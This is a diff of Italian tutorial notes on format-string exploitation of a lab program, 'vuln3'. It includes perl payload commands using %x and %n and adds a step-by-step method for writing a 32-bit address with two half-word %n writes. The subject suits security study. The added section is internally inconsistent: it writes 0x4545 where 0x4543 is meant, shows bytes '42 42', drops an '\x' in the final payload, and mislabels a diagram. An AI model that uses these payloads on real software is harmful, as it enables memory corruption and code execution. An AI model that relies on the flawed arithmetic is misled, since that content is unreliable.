@@ -380,7 +380,7 @@ Cosa fa:
         |       |----------------------|         
         |       |          ...         |         
         |       |----------------------|         
-        |       |       0 o altra roba |  buf[4-7]  e %x, numero 2  (qui sta per scrivere la lettura di buf[0-3] come hex!   
+        |       |       0 o altra roba |  buf[4-7]  e %x, numero 2  (qui sta per scrivere la lettura di buf[0-3]!   
         |       |----------------------|         
         |       |         AAAA         |  buf[0-3]  e %x, numero 1  (appena scritto!)  
         |       |----------------------|         
@@ -435,7 +435,7 @@ Eccola lì, comoda all'inizio! La prima AAAA è effetivamente la printf del cont
 $ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF %x %X %x %x "')"
 buffer: ▒▒▒▒ bffff6cc 66666220 63366666 36362063
 ```
-ho il mio target 0xBFFFF6CC comodo all'inizio! (preceduto infatti dalla stampa dei raw bytes che sono stati scritti da snprintf).
+ho il mio target 0xBFFFF6CC comodo all'inizio! (preceduto infatti dalla stampa dei raw bytes che sono stati scritti da snprintf). E se al posto di `%x` usi `%n`:
 ```
 $ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF %5c %1\$x "')"
 buffer: ▒▒▒▒     ▒ bffff6cc
@@ -477,6 +477,78 @@ $ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF%1000c%1\$x"')"
 Da questo esempio si vede anche quanto è comodo il trucco usato da vuln3.c! Niente allineamenti, niente calcoli, solo diretta stampa del numero di caratteri.
 
 ### Domanda 5: ok, belissimo, ma così posso stampare solo valori "non troppo grandi". Di fatto un indirizzo è un numero dell'ordine dei milioni
+Scrivere un indirizzo a 32 bit equivale a scrivere 2 words (16 + 16 bit). Possiamo farlo con due operazioni, scrivendo prima in **target1** la word più in nasso sullo stack (i 16 MSB dell'indirizzo) e poi la word **target2** più in alto (i 16 LSB). Queste due scritture però dobbiamo farle con la stessa format string. Ci serve quindi:
+- gli indirizzi target1 e target2 (2 indirizzi di due word, quindi due indirizzi distanti l'uno dall'altro 2 byte (16 bit))
+- la posizone (%POS\$n)
+Vediamo passo passo:
+1. posizionare gli indirizzi target sullo stack come visto fin'ora
+2. trovare la loro poszione come visto fin'ora
+   ```
+   INDIRIZZI ALTI
+   |----------------------|
+   |         target2      | posizione N+1
+   |----------------------|
+   |        target1       | posizione N
+   |----------------------|
+   INDIRIZZI ALTI
+
+   in tutto questo ricorda sempre che la memoria è indirizzata al byte,
+   ma noi la visualiziamo (per nostra convenzione) indirizzata a 4 byte
+
+   INDIRIZZI ALTI
+   |----------------------|
+   | *target2  | *target1 | indirizzo target2 | indirizzo target1
+   |----------------------|
+   INDIRIZZI ALTI
+   ```
+   usando `%N\$x` printiamo target1 e `%N+1\$x` target2 (entambi in hex). 
+3. supponiamo che vogliamo scrivere negli indirizzi target 0x45434241: in memoria dovrebbe essere scritto così per essere poi letto correttamente:
+   ```
+   INDIRIZZI ALTI
+   |----------------------|
+   |    \x41\x42\x43\x45  | 
+   |----------------------|
+   INDIRIZZI BASSI
+   ```
+   quindi per prima cosa **dobbiamo scrivere 0x4241 in target2**
+4. seconda cosa da fare: **scrivere 0x4545 in target1**
+Graficamente, supponendo che l'indirizzo target sia 0xBFFFF6CC:
+```
+INDIRIZZI ALTI
+|----------------------|
+| 0xBFFFF6CE (sotto +2)| posizione N+1
+|----------------------|
+|      0xBFFFF6CC      | posizione N
+|----------------------|
+INDIRIZZI ALTI
+
+INDIRIZZI ALTI
+         <--- verso di lettura
+        0xBFFFF6CE | 0xBFFFF6CC
+        |----------------------|
+        |  45 43   | 42 42     | 
+        |----------------------|
++4 byte <--- verso di scrittura  +0 byte
+
+INDIRIZZI ALTI
+```
+Quindi, la format string sarà:
+- 0x4241: in decimale questo è 16961
+- 0x4543: in decimale è 17731, ma è la parte più "a destra"/"in alto", quindi quella che scriviamo per seconda: quindi scriveremo tutto quello che abbiamo scritto fin'ora + quello che server per scrivere 17731 (tra poco sarà più chiaro)
+  quindi 17731-16961 = 770
+- nella format string però dobbiamo prima di tutto scrivere i due target address: 2 word * 2 indirizzi = 8 byte gia scritti, e questi vengono contati da `%n`, quindo dobbiamo sottrarre a 16961 - 8 = 16953
+Finalmente abbiamo la format string: **"\cc\xf6\xff\xbf\xce\xf6\xff\xbf%16953c%N\$n%00770c%N+1\$n"**
+```
+\cc\xf6\xff\xbf   \xce\xf6\xff\xbf   %16953c    %N\$n    %00770c     %N+1\$n
+_______________| |_______________|  |_______|  |_____|  |_______|  |________|
+target1 (4B)       target2(4B)          |         |          |          |
+                                     stampa     salva       +770         in *(posizione N+1)-> target2
+                                     16953      numero
+                                    caratteri     car. stampanti finora
+                                   + 8           in *(posizione N)-> target1
+                                 precedenti     
+
+```
 
 ## Contromisure
 ## Conclusioni
